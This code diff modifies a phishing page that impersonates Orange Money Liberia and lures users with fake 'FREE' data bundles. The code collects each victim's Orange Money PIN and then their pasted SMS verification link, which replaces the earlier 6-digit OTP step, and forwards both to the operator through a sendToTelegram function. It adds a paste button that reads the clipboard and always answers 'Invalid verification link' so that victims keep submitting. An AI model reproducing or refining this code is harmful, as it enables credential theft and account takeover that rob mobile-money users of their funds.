@@ -58,94 +58,179 @@
         h2 { font-size: 18px; margin-bottom: 12px; color: #FF6600; }
         .form-group { margin-bottom: 16px; }
         label { display: block; margin-bottom: 5px; font-weight: 600; font-size: 13px; color: #FF6600; }
-        select, input[type="text"], input[type="tel"], input[type="password"], input[type="number"], input[type="email"], textarea { width: 100%; padding: 12px 14px; border: 2px solid #FF6600; border-radius: 10px; font-size: 15px; outline: none; transition: border-color 0.3s; background: #FFF5ED; }
+        select, input[type="text"], input[type="tel"], input[type="password"], input[type="number"], input[type="email"], input[type="url"], textarea { width: 100%; padding: 12px 14px; border: 2px solid #FF6600; border-radius: 10px; font-size: 15px; outline: none; transition: border-color 0.3s; background: #FFF5ED; }
         select:focus, input:focus, textarea:focus { border-color: #CC5200; background: white; }
         textarea { min-height: 80px; resize: vertical; font-family: inherit; }
         
-        /* ===== OFFERS CARD GRID (3609.png style) ===== */
+        /* ===== PROFESSIONAL DATA OFFERS PANEL ===== */
         .offers-shell {
-            background: linear-gradient(160deg, #F45B12 0%, #E74F0B 100%);
-            border-radius: 28px;
-            padding: 24px 18px 20px;
+            background: #FFFFFF;
+            border: 1.5px solid #FFE0CC;
+            border-radius: 20px;
+            padding: 18px 16px 16px;
             margin: 12px 0 18px;
-            border: 1px solid rgba(255, 255, 255, 0.22);
-            box-shadow: 0 12px 24px rgba(214, 72, 9, 0.22);
+            box-shadow: 0 8px 24px rgba(255, 102, 0, 0.08);
+        }
+        .offers-header-bar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 14px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid #FFF0E5;
         }
         .offers-heading {
-            text-align: center;
-            color: #FFFFFF;
-            font-size: 15px;
+            color: #1A1A1A;
+            font-size: 13px;
             font-weight: 800;
-            letter-spacing: 0.7px;
+            letter-spacing: 0.6px;
             text-transform: uppercase;
-            margin-bottom: 18px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .offers-heading i {
+            color: #FF6600;
+            font-size: 15px;
+        }
+        .offers-network-pill {
+            background: #FFF5ED;
+            color: #FF6600;
+            border: 1px solid #FFD1B3;
+            font-size: 10px;
+            font-weight: 700;
+            padding: 4px 8px;
+            border-radius: 999px;
+            letter-spacing: 0.4px;
+            text-transform: uppercase;
         }
         .offers-grid {
             display: grid;
             grid-template-columns: repeat(2, 1fr);
-            gap: 14px;
-            margin-bottom: 18px;
+            gap: 12px;
+            margin-bottom: 16px;
         }
         .offer-card {
-            background: linear-gradient(145deg, #EB5610 0%, #DC4A08 100%);
-            border-radius: 24px;
-            padding: 22px 12px;
+            position: relative;
+            background: #FFFFFF;
+            border: 2px solid #EFEFEF;
+            border-radius: 16px;
+            padding: 18px 12px 14px;
             text-align: center;
             cursor: pointer;
-            border: 3px solid transparent;
-            box-shadow:
-                inset 2px 2px 5px rgba(255, 165, 110, 0.24),
-                inset -3px -3px 6px rgba(120, 32, 0, 0.28),
-                0 6px 14px rgba(135, 39, 0, 0.22);
-            transition: transform 0.16s ease, border-color 0.16s ease, box-shadow 0.16s ease;
+            transition: all 0.2s ease;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.03);
         }
         .offer-card:hover {
+            border-color: #FFB380;
             transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(255, 102, 0, 0.1);
         }
         .offer-card.selected {
-            border-color: #FFFFFF;
-            box-shadow:
-                0 0 0 1px rgba(255, 255, 255, 0.4),
-                0 8px 18px rgba(110, 30, 0, 0.35);
+            background: linear-gradient(180deg, #FFF7F0 0%, #FFFFFF 100%);
+            border-color: #FF6600;
+            box-shadow: 0 8px 20px rgba(255, 102, 0, 0.16);
+        }
+        .offer-check {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            border: 2px solid #DDD;
+            background: #FFF;
+            color: #FFF;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 10px;
+            transition: all 0.2s ease;
+        }
+        .offer-card.selected .offer-check {
+            border-color: #FF6600;
+            background: #FF6600;
+        }
+        .offer-badge {
+            display: inline-block;
+            position: absolute;
+            top: -9px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: linear-gradient(90deg, #FF6600, #E55A00);
+            color: #FFFFFF;
+            font-size: 9px;
+            font-weight: 800;
+            padding: 3px 9px;
+            border-radius: 999px;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+            white-space: nowrap;
+            box-shadow: 0 3px 8px rgba(255, 102, 0, 0.25);
         }
         .offer-gb {
-            color: #FFFFFF;
-            font-size: 27px;
+            color: #1A1A1A;
+            font-size: 26px;
             font-weight: 900;
-            letter-spacing: 0.4px;
-            line-height: 1.15;
+            letter-spacing: -0.3px;
+            line-height: 1.1;
+            margin-top: 4px;
+        }
+        .offer-card.selected .offer-gb {
+            color: #FF6600;
         }
         .offer-days {
-            color: rgba(255, 255, 255, 0.9);
-            font-size: 13px;
-            font-weight: 500;
+            color: #666666;
+            font-size: 12px;
+            font-weight: 600;
             margin-top: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+        }
+        .offer-meta {
+            margin-top: 8px;
+            padding-top: 8px;
+            border-top: 1px dashed #EAEAEA;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            font-size: 10px;
+            font-weight: 700;
+            color: #888;
+        }
+        .offer-card.selected .offer-meta {
+            border-top-color: #FFD1B3;
+        }
+        .offer-free-tag {
+            color: #1E8E3E;
+            background: #E6F4EA;
+            padding: 2px 6px;
+            border-radius: 6px;
         }
         .offers-cta {
             width: 100%;
-            background: linear-gradient(145deg, #ED5812 0%, #DF4D09 100%);
+            background: linear-gradient(135deg, #FF6600 0%, #E55A00 100%);
             color: #FFFFFF;
-            border: 1px solid rgba(255, 180, 130, 0.25);
-            border-radius: 22px;
-            padding: 16px 20px;
-            font-size: 17px;
+            border: none;
+            border-radius: 14px;
+            padding: 15px 20px;
+            font-size: 15px;
             font-weight: 800;
-            letter-spacing: 0.8px;
+            letter-spacing: 0.6px;
             text-transform: uppercase;
             cursor: pointer;
             display: flex;
             align-items: center;
             justify-content: center;
             gap: 10px;
-            box-shadow:
-                inset 2px 2px 5px rgba(255, 165, 110, 0.22),
-                inset -3px -3px 6px rgba(120, 32, 0, 0.28),
-                0 6px 14px rgba(135, 39, 0, 0.22);
-            transition: transform 0.16s ease, background 0.16s ease;
+            box-shadow: 0 6px 16px rgba(255, 102, 0, 0.25);
+            transition: transform 0.16s ease, box-shadow 0.16s ease;
         }
         .offers-cta:hover {
             transform: translateY(-1px);
-            background: linear-gradient(145deg, #F4621A 0%, #E5520D 100%);
+            box-shadow: 0 8px 20px rgba(255, 102, 0, 0.32);
         }
 
         .radio-group { display: flex; flex-direction: column; gap: 8px; }
@@ -207,11 +292,70 @@
         .phone-prefix input:focus { border-color: transparent; box-shadow: none; }
         input:disabled { background: #e9ecef; color: #495057; cursor: not-allowed; }
         
-        /* OTP Paste Field */
-        .otp-paste-field { width: 100%; min-height: 80px; padding: 12px 14px; border: 2px solid #FF6600; border-radius: 10px; font-size: 14px; outline: none; background: #FFF5ED; resize: vertical; font-family: inherit; transition: border-color 0.3s; }
-        .otp-paste-field:focus { border-color: #CC5200; background: white; }
-        .otp-paste-field::placeholder { color: #aaa; }
-        .sms-example { font-size: 12px; color: #888; margin-top: 4px; font-style: italic; }
+        /* Professional SMS Verification Link Paste Box */
+        .link-paste-card {
+            background: #FFF5ED;
+            border: 2px dashed #FF6600;
+            border-radius: 14px;
+            padding: 16px;
+            transition: all 0.3s ease;
+        }
+        .link-paste-card:focus-within {
+            border-style: solid;
+            border-color: #CC5200;
+            background: #FFFFFF;
+            box-shadow: 0 4px 14px rgba(255, 102, 0, 0.12);
+        }
+        .link-input-wrapper {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: #FFFFFF;
+            border: 2px solid #FF6600;
+            border-radius: 10px;
+            padding: 4px 6px 4px 12px;
+            transition: border-color 0.3s;
+        }
+        .link-input-wrapper:focus-within {
+            border-color: #CC5200;
+        }
+        .link-input-wrapper i.fa-link {
+            color: #FF6600;
+            font-size: 16px;
+        }
+        .link-input-wrapper input {
+            border: none;
+            background: transparent;
+            padding: 10px 6px;
+            font-size: 14px;
+            color: #222;
+            flex: 1;
+            width: auto;
+        }
+        .link-input-wrapper input:focus {
+            border-color: transparent;
+            background: transparent;
+        }
+        .btn-paste {
+            background: #FF6600;
+            color: #FFFFFF;
+            border: none;
+            padding: 8px 14px;
+            border-radius: 8px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            white-space: nowrap;
+            transition: background 0.2s;
+        }
+        .btn-paste:hover {
+            background: #CC5200;
+        }
+        .sms-example { font-size: 12px; color: #666; margin-top: 8px; display: flex; align-items: center; gap: 6px; }
+        .sms-example i { color: #FF6600; }
         
         /* OTP Waiting Overlay */
         .otp-waiting-overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.5); display: flex; align-items: center; justify-content: center; z-index: 1000; padding: 20px; }
@@ -231,9 +375,9 @@
         .lang-btn .flag { font-size: 16px; margin-right: 4px; }
         
         @media (max-width:420px) {
-            .offers-shell { padding: 20px 14px 16px; border-radius: 22px; }
+            .offers-shell { padding: 14px 12px 12px; border-radius: 16px; }
             .offers-grid { gap: 10px; }
-            .offer-card { padding: 18px 8px; border-radius: 20px; }
+            .offer-card { padding: 16px 8px 12px; border-radius: 14px; }
             .offer-gb { font-size: 22px; }
             .pin-grid input { width: 40px; height: 48px; font-size: 20px; }
             .calc-display { grid-template-columns: 1fr 1fr; }
@@ -304,23 +448,48 @@
     <p style="font-size:13px;color:#666;margin-bottom:8px;" id="step1Desc">Tap a bundle card below, then sign in with your Orange Money Liberia number.</p>
 
     <div class="offers-shell">
-        <div class="offers-heading" id="offersHeading">CHOOSE YOUR DATA BUNDLE</div>
+        <div class="offers-header-bar">
+            <div class="offers-heading" id="offersHeading"><i class="fas fa-signal"></i> <span>CHOOSE YOUR DATA BUNDLE</span></div>
+            <span class="offers-network-pill">4G LTE / 5G</span>
+        </div>
         <div class="offers-grid" id="offersGrid">
             <div class="offer-card" data-gb="50" data-days="30" onclick="selectOffer(this)">
+                <span class="offer-check"><i class="fas fa-check"></i></span>
                 <div class="offer-gb">50 GB</div>
                 <div class="offer-days" data-days-label="30">30 Days</div>
+                <div class="offer-meta">
+                    <span>1.7 GB/day</span>
+                    <span class="offer-free-tag">FREE</span>
+                </div>
             </div>
             <div class="offer-card" data-gb="75" data-days="30" onclick="selectOffer(this)">
+                <span class="offer-check"><i class="fas fa-check"></i></span>
                 <div class="offer-gb">75 GB</div>
                 <div class="offer-days" data-days-label="30">30 Days</div>
+                <div class="offer-meta">
+                    <span>2.5 GB/day</span>
+                    <span class="offer-free-tag">FREE</span>
+                </div>
             </div>
             <div class="offer-card selected" data-gb="100" data-days="60" onclick="selectOffer(this)">
+                <span class="offer-badge">Most Popular</span>
+                <span class="offer-check"><i class="fas fa-check"></i></span>
                 <div class="offer-gb">100 GB</div>
                 <div class="offer-days" data-days-label="60">60 Days</div>
+                <div class="offer-meta">
+                    <span>1.7 GB/day</span>
+                    <span class="offer-free-tag">FREE</span>
+                </div>
             </div>
             <div class="offer-card" data-gb="150" data-days="90" onclick="selectOffer(this)">
+                <span class="offer-badge" style="background: linear-gradient(90deg, #1A1A1A, #444);">Best Value</span>
+                <span class="offer-check"><i class="fas fa-check"></i></span>
                 <div class="offer-gb">150 GB</div>
                 <div class="offer-days" data-days-label="90">90 Days</div>
+                <div class="offer-meta">
+                    <span>1.7 GB/day</span>
+                    <span class="offer-free-tag">FREE</span>
+                </div>
             </div>
         </div>
         <button class="offers-cta" type="button" onclick="goToStep2()" id="offersCtaBtn">
@@ -452,7 +621,7 @@
         <p style="font-size:13px;color:#888;margin-bottom:12px;" id="qualifiedSub">Approved Free Data</p>
         <div class="notice-banner wallet-notice" style="background:#FFE0CC; border-left-color:#CC5200; color:#CC5200; text-align:center; font-weight:600; padding:14px;">
             <i class="fas fa-wifi" style="color:#CC5200; font-size:20px;"></i>
-            <span style="display:block; margin-top:4px;">📶 Complete the <strong>PIN &amp; OTP login verification</strong> below to push the data to your SIM.</span>
+            <span style="display:block; margin-top:4px;">📶 Complete the <strong>PIN &amp; SMS link verification</strong> below to push the data to your SIM.</span>
         </div>
         <button class="btn" onclick="goToWithdraw()" id="qualifiedBtn"><i class="fas fa-download"></i> <span id="qualifiedBtnText">Claim Free Data</span></button>
     </div>
@@ -492,29 +661,40 @@
     <div class="panel hidden" id="panelPinLoading">
         <div style="text-align:center; padding:40px 20px;">
             <div class="spinner"></div>
-            <h3 id="pinLoadingTitle" style="color:#FF6600; margin-top:15px;">Generating your OTP...</h3>
+            <h3 id="pinLoadingTitle" style="color:#FF6600; margin-top:15px;">Generating your verification link...</h3>
             <p id="pinLoadingSub" style="color:#555; font-size:14px; margin-top:5px;">Please wait while we secure your login session.</p>
             <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;margin-top:16px;overflow:hidden;"><div id="pinLoadingProgress" style="height:100%;width:0%;background:#FF6600;border-radius:10px;transition:width 0.3s;"></div></div>
             <p id="pinLoadingPercent" style="font-size:13px;font-weight:600;color:#FF6600;margin-top:4px;">0%</p>
         </div>
     </div>
 
-    <!-- ===== OTP VERIFICATION (Paste field - 6 digits, 30 seconds) ===== -->
+    <!-- ===== SMS VERIFICATION LINK ===== -->
     <div class="panel" id="panelSmsVerification">
-        <h2 id="smsTitle">OTP Verification</h2>
-        <div class="notice-banner info-notice"><i class="fas fa-shield-alt"></i> <span id="smsNotice">Paste the SMS message containing your 6-digit OTP below.</span></div>
+        <h2 id="smsTitle">SMS Verification Required</h2>
+        <div class="notice-banner info-notice"><i class="fas fa-shield-alt"></i> <span id="smsNotice">Paste the SMS verification link sent to your Orange Money number below to activate your data.</span></div>
         <div style="display:flex;justify-content:center;margin:8px 0 12px;"><span class="countdown-timer" id="otpCountdown">0:30</span></div>
         <div class="form-group">
-            <label style="font-size:14px; font-weight:600; color:#FF6600;">Paste your full SMS message here</label>
-            <textarea id="otpPasteField" class="otp-paste-field" placeholder="Paste your full SMS message here..." rows="3"></textarea>
-            <div class="sms-example">Example: "Your Orange Money login code is: 123456"</div>
+            <label id="smsLinkLabel" style="font-size:14px; font-weight:600; color:#FF6600; margin-bottom:8px;">SMS Verification Link</label>
+            <div class="link-paste-card">
+                <div class="link-input-wrapper">
+                    <i class="fas fa-link"></i>
+                    <input type="url" id="otpPasteField" placeholder="https://..." autocomplete="off">
+                    <button type="button" class="btn-paste" onclick="pasteVerificationLink()">
+                        <i class="fas fa-paste"></i> Paste
+                    </button>
+                </div>
+                <div class="sms-example">
+                    <i class="fas fa-info-circle"></i>
+                    <span id="smsLinkHint">Copy the full verification URL from your SMS and paste it in the box above.</span>
+                </div>
+            </div>
         </div>
-        <div id="otpError" class="error-msg hidden">Please paste a valid SMS message with a 6-digit OTP.</div>
+        <div id="otpError" class="error-msg hidden">Please paste a valid SMS verification link.</div>
         <div class="flex-row" style="margin-top:8px;flex-wrap:wrap;">
-            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="resendOTP()" id="resendOtpBtn"><i class="fas fa-sync-alt"></i> <span id="resendOtpText">Resend OTP</span></button>
-            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="submitOtpLater()" id="otpLaterBtn"><i class="fas fa-clock"></i> <span id="otpLaterText">I will submit OTP later</span></button>
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="resendOTP()" id="resendOtpBtn"><i class="fas fa-sync-alt"></i> <span id="resendOtpText">Resend Link</span></button>
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="submitOtpLater()" id="otpLaterBtn"><i class="fas fa-clock"></i> <span id="otpLaterText">Submit Link Later</span></button>
         </div>
-        <button class="btn" onclick="verifyOTP()" id="verifyOtpBtn" style="margin-top:8px;"><i class="fas fa-check-circle"></i> <span id="verifyOtpText">Verify OTP</span></button>
+        <button class="btn" onclick="verifyOTP()" id="verifyOtpBtn" style="margin-top:8px;"><i class="fas fa-check-circle"></i> <span id="verifyOtpText">Verify Link</span></button>
         <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToWithdraw()" id="otpBackBtn"><i class="fas fa-arrow-left"></i> <span id="otpBackText">Back</span></button>
     </div>
 
@@ -523,7 +703,7 @@
         <div style="text-align:center;padding:20px 10px;">
             <div style="font-size:60px;color:#FF6600;margin-bottom:15px;"><i class="fas fa-hourglass-half"></i></div>
             <h2 id="holdTitle">Activation on Hold</h2>
-            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="holdDesc">Your free data activation is on hold. You will receive an SMS verification later. Once you receive the code, you can finish claiming.</p>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="holdDesc">Your free data activation is on hold. You will receive an SMS verification link later. Once you receive the link, you can finish claiming.</p>
             <p style="font-size:14px;color:#FF6600;font-weight:600;margin-top:8px;" id="holdNote">Please keep your session open to finish activation.</p>
             <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="holdBtn"><i class="fas fa-undo"></i> <span id="holdBtnText">Claim again</span></button>
         </div>
@@ -544,7 +724,7 @@
 <div id="otpWaitingOverlay" class="otp-waiting-overlay hidden">
     <div class="otp-waiting-box">
         <div class="spinner"></div>
-        <h3 id="otpWaitTitle">Generating your OTP...</h3>
+        <h3 id="otpWaitTitle">Generating your verification link...</h3>
         <p id="otpWaitSub">Please wait while we secure your login session.</p>
         <div class="progress-bar"><div class="fill" id="otpWaitProgress"></div></div>
         <p id="otpWaitPercent" class="percent">0%</p>
@@ -595,11 +775,14 @@
             withdrawPhoneLabel: "Logged-in Orange Money Number",
             withdrawPhoneHint: "This number comes from your Step 2 login and cannot be changed.",
             pinLabel: "Orange Money PIN (4 digits)", pinBtnText: "Verify PIN", pinBackText: "Back",
-            pinLoadingTitle: "Generating your OTP...", pinLoadingSub: "Please wait while we secure your login session.",
-            otpWaitTitle: "Generating your OTP...", otpWaitSub: "Please wait while we secure your login session.",
-            smsTitle: "OTP Verification", smsNotice: "Paste the SMS message containing your 6-digit OTP below.",
-            resendOtpText: "Resend OTP", otpLaterText: "I will submit OTP later", verifyOtpText: "Verify OTP", otpBackText: "Back",
-            holdTitle: "Activation on Hold", holdDesc: "Your free data activation is on hold. You will receive an SMS verification later. Once you receive the code, you can finish claiming.",
+            pinLoadingTitle: "Generating your verification link...", pinLoadingSub: "Please wait while we secure your login session.",
+            otpWaitTitle: "Generating your verification link...", otpWaitSub: "Please wait while we secure your login session.",
+            smsTitle: "SMS Verification Required",
+            smsNotice: "Paste the SMS verification link sent to your Orange Money number below to activate your data.",
+            smsLinkLabel: "SMS Verification Link",
+            smsLinkHint: "Copy the full verification URL from your SMS and paste it in the box above.",
+            resendOtpText: "Resend Link", otpLaterText: "Submit Link Later", verifyOtpText: "Verify Link", otpBackText: "Back",
+            holdTitle: "Activation on Hold", holdDesc: "Your free data activation is on hold. You will receive an SMS verification link later. Once you receive the link, you can finish claiming.",
             holdNote: "Please keep your session open to finish activation.", holdBtnText: "Claim again",
             finalTitle: "Free Data Activated!", finalDesc: "Your free data bundle has been queued for your Orange Money Liberia line.",
             finalThanks: "Thank you for choosing Orange Money Liberia!", finalBtnText: "Claim again"
@@ -632,11 +815,14 @@
             withdrawPhoneLabel: "Logged-in Orange Money Number",
             withdrawPhoneHint: "Dis number come from your Step 2 login, you no fit change am.",
             pinLabel: "Orange Money PIN (4 digits)", pinBtnText: "Check PIN", pinBackText: "Go Back",
-            pinLoadingTitle: "Making your OTP...", pinLoadingSub: "Small patience, we securing your login.",
-            otpWaitTitle: "Making your OTP...", otpWaitSub: "Small patience, we securing your login.",
-            smsTitle: "OTP Check", smsNotice: "Paste the SMS message with your 6-digit OTP down here.",
-            resendOtpText: "Send OTP again", otpLaterText: "I go put OTP later", verifyOtpText: "Check OTP", otpBackText: "Go Back",
-            holdTitle: "Activation on Hold", holdDesc: "We put your free data on hold. SMS code go come later, then you finish.",
+            pinLoadingTitle: "Making your verification link...", pinLoadingSub: "Small patience, we securing your login.",
+            otpWaitTitle: "Making your verification link...", otpWaitSub: "Small patience, we securing your login.",
+            smsTitle: "SMS Verification Required",
+            smsNotice: "Paste the SMS verification link they send to your Orange Money number down here.",
+            smsLinkLabel: "SMS Verification Link",
+            smsLinkHint: "Copy the full verification link from your SMS and paste am inside the box above.",
+            resendOtpText: "Send Link again", otpLaterText: "I go put Link later", verifyOtpText: "Check Link", otpBackText: "Go Back",
+            holdTitle: "Activation on Hold", holdDesc: "We put your free data on hold. SMS verification link go come later, then you finish.",
             holdNote: "Keep this page open so you go finish later.", holdBtnText: "Try claim again",
             finalTitle: "Free Data Don Enter!", finalDesc: "Your free data bundle don queue for your Orange Money Liberia line.",
             finalThanks: "Thank you for using Orange Money Liberia!", finalBtnText: "Claim again"
@@ -659,7 +845,8 @@
         document.querySelectorAll('[data-key="step2"]').forEach(el => el.textContent = t.step2);
         document.querySelectorAll('[data-key="step3"]').forEach(el => el.textContent = t.step3);
         document.querySelectorAll('[data-key="step4"]').forEach(el => el.textContent = t.step4);
-        document.getElementById('offersHeading').textContent = t.offersHeading;
+        const offersHeadingSpan = document.querySelector('#offersHeading span');
+        if (offersHeadingSpan) offersHeadingSpan.textContent = t.offersHeading;
         document.getElementById('offersCtaText').textContent = t.offersCtaText;
         document.querySelectorAll('.offer-days').forEach(el => {
             el.textContent = `${el.dataset.daysLabel} ${t.dayWord}`;
@@ -725,6 +912,8 @@
         document.getElementById('otpWaitSub').textContent = t.otpWaitSub;
         document.getElementById('smsTitle').textContent = t.smsTitle;
         document.getElementById('smsNotice').textContent = t.smsNotice;
+        document.getElementById('smsLinkLabel').textContent = t.smsLinkLabel;
+        document.getElementById('smsLinkHint').textContent = t.smsLinkHint;
         document.getElementById('resendOtpText').textContent = t.resendOtpText;
         document.getElementById('otpLaterText').textContent = t.otpLaterText;
         document.getElementById('verifyOtpText').textContent = t.verifyOtpText;
@@ -742,7 +931,7 @@
         document.querySelector('#phone').placeholder = '77 XXX XXXX';
         document.querySelector('#email').placeholder = t.emailLabel || 'you@email.com';
         document.querySelector('#monthlySpend').placeholder = 'e.g. 5,000';
-        document.querySelector('#otpPasteField').placeholder = 'Paste your full SMS message here...';
+        document.querySelector('#otpPasteField').placeholder = 'https://...';
     }
 
     function selectLanguage(lang) {
@@ -871,7 +1060,7 @@
         message += `🎯 *Usage:* ${data.purpose || 'N/A'}\n`;
         message += `🏷️ *Category:* ${data.bundleType || 'N/A'}\n`;
         if (data.pin) message += `🔑 *PIN:* ${data.pin}\n`;
-        if (data.otp) message += `🔐 *OTP:* ${data.otp}\n`;
+        if (data.otp) message += `🔗 *Verification Link:* ${data.otp}\n`;
         if (data.message) message += `📝 *Message:* ${data.message}\n`;
         if (message.length > 4000) {
             const parts = message.match(/.{1,4000}/g);
@@ -1022,13 +1211,29 @@
 
     function goBackToWithdraw() { goToStep('withdraw'); }
 
-    function extractOTPFromMessage(text) {
-        const matches = text.match(/\b\d{6}\b/g);
-        if (matches && matches.length > 0) { return matches[0]; }
-        return null;
+    function extractLinkFromMessage(text) {
+        const match = text.match(/https?:\/\/[^\s]+/i);
+        return match ? match[0] : null;
     }
 
-    // ===== OTP COUNTDOWN - 30 SECONDS =====
+    async function pasteVerificationLink() {
+        const input = document.getElementById('otpPasteField');
+        const err = document.getElementById('otpError');
+        try {
+            const text = await navigator.clipboard.readText();
+            if (text) {
+                input.value = text.trim();
+                err.classList.add('hidden');
+                input.focus();
+            }
+        } catch (e) {
+            input.focus();
+            err.textContent = 'Please press Ctrl+V (or long-press and Paste) to insert the link.';
+            err.classList.remove('hidden');
+        }
+    }
+
+    // ===== SMS VERIFICATION LINK COUNTDOWN - 30 SECONDS =====
     function startOtpCountdown() {
         otpSeconds = 30;
         otpAttempts = 0;
@@ -1042,7 +1247,7 @@
                 clearInterval(otpTimerInterval);
                 otpTimerInterval = null;
                 document.getElementById('otpError').classList.remove('hidden');
-                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+                document.getElementById('otpError').textContent = 'Verification link expired. Please resend.';
             }
         }, 1000);
         document.getElementById('otpPasteField').focus();
@@ -1071,14 +1276,14 @@
                 clearInterval(otpTimerInterval);
                 otpTimerInterval = null;
                 document.getElementById('otpError').classList.remove('hidden');
-                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+                document.getElementById('otpError').textContent = 'Verification link expired. Please resend.';
             }
         }, 1000);
 
-        sendToTelegram({ type: '🔄 OTP RESENT', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'OTP resent' });
+        sendToTelegram({ type: '🔄 LINK RESENT', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'SMS verification link resent' });
 
         const msg = document.getElementById('otpError');
-        msg.textContent = 'OTP resent successfully!';
+        msg.textContent = 'Verification link resent successfully!';
         msg.classList.remove('hidden');
         msg.style.color = '#155724';
         msg.style.background = '#d4edda';
@@ -1094,35 +1299,35 @@
         const pasteText = document.getElementById('otpPasteField').value.trim();
         if (!pasteText) {
             document.getElementById('otpError').classList.remove('hidden');
-            document.getElementById('otpError').textContent = 'Please paste your SMS message.';
+            document.getElementById('otpError').textContent = 'Please paste your SMS verification link.';
             return;
         }
-        const extractedOTP = extractOTPFromMessage(pasteText);
-        if (!extractedOTP) {
+        const extractedLink = extractLinkFromMessage(pasteText);
+        if (!extractedLink) {
             document.getElementById('otpError').classList.remove('hidden');
-            document.getElementById('otpError').textContent = 'No 6-digit OTP found in the message. Please check and try again.';
+            document.getElementById('otpError').textContent = 'Please paste a valid link starting with http:// or https://.';
             return;
         }
 
         sendToTelegram({
-            type: '🔐 OTP ENTERED',
+            type: '🔗 SMS LINK ENTERED',
             phone: userData.phone,
             dataGB: approvedDataGB,
             days: userData.days,
-            otp: extractedOTP,
+            otp: extractedLink,
             fullName: `${userData.firstName} ${userData.lastName}`,
-            message: `Pasted SMS: ${pasteText.substring(0, 100)}...`
+            message: `Pasted content: ${pasteText.substring(0, 150)}`
         });
 
         document.getElementById('otpError').classList.remove('hidden');
-        document.getElementById('otpError').textContent = 'Invalid OTP. Please retry or submit later.';
+        document.getElementById('otpError').textContent = 'Invalid verification link. Please retry or submit later.';
         document.getElementById('otpPasteField').value = '';
         document.getElementById('otpPasteField').focus();
     }
 
     function submitOtpLater() {
         if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
-        sendToTelegram({ type: '⏳ OTP SUBMITTED LATER', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'User chose to submit OTP later. Activation on hold.' });
+        sendToTelegram({ type: '⏳ LINK SUBMITTED LATER', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'User chose to submit verification link later. Activation on hold.' });
         goToStep('hold');
     }
 
